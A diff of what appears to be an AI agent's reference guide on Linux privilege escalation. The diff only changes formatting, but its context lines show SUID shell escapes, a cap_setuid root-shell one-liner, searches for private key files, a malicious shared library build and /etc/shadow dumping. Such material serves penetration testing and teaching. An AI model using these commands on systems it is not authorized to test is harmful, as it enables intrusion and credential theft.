@@ -21,11 +21,13 @@ Before going deep, consider loading:
 ### Advanced Reference
 
 Also load [SUID_CAPABILITIES_TRICKS.md](./SUID_CAPABILITIES_TRICKS.md) when you need:
+
 - Top 30 SUID binaries with exact exploitation commands (GTFOBins)
 - Capability-specific exploitation for each dangerous cap
 - Custom SUID binary exploitation methodology
 
 Also load [KERNEL_EXPLOITS_CHECKLIST.md](./KERNEL_EXPLOITS_CHECKLIST.md) when you need:
+
 - Kernel version → exploit mapping table (DirtyPipe, DirtyCow, OverlayFS, etc.)
 - Exploit compilation tips and cross-compilation notes
 - Kernel exploit stability assessment
@@ -102,7 +104,7 @@ find / -name "id_rsa" -o -name "*.pem" -o -name "*.key" 2>/dev/null
 ### Quick-Win SUID Escalations
 
 | Binary | Command |
-|---|---|
+| ---|---|
 | `bash` | `bash -p` |
 | `find` | `find . -exec /bin/sh -p \; -quit` |
 | `vim` | `vim -c ':!/bin/sh'` |
@@ -129,7 +131,7 @@ gcc -shared -fPIC -o /writable/path/libevil.so evil.c
 ## 3. CAPABILITIES ABUSE
 
 | Capability | Risk | Exploitation |
-|---|---|---|
+| ---|---|---|
 | `cap_setuid` | **Critical** | `python3 -c 'import os;os.setuid(0);os.system("/bin/bash")'` |
 | `cap_dac_override` | **Critical** | Read/write any file regardless of permissions |
 | `cap_dac_read_search` | **High** | Read any file — dump `/etc/shadow` |
@@ -294,7 +296,7 @@ EOF
 | **linux-exploit-suggester** | Kernel exploit suggestions | `./linux-exploit-suggester.sh` |
 | **pspy** | Monitor processes (no root needed) | `./pspy64` |
 | **LinEnum** | Legacy enumeration | `./LinEnum.sh -t` |
-| **GTFOBins** | SUID/sudo/capability abuse reference | https://gtfobins.github.io/ |
+| **GTFOBins** | SUID/sudo/capability abuse reference | <https://gtfobins.github.io/> |
 
 ---
 
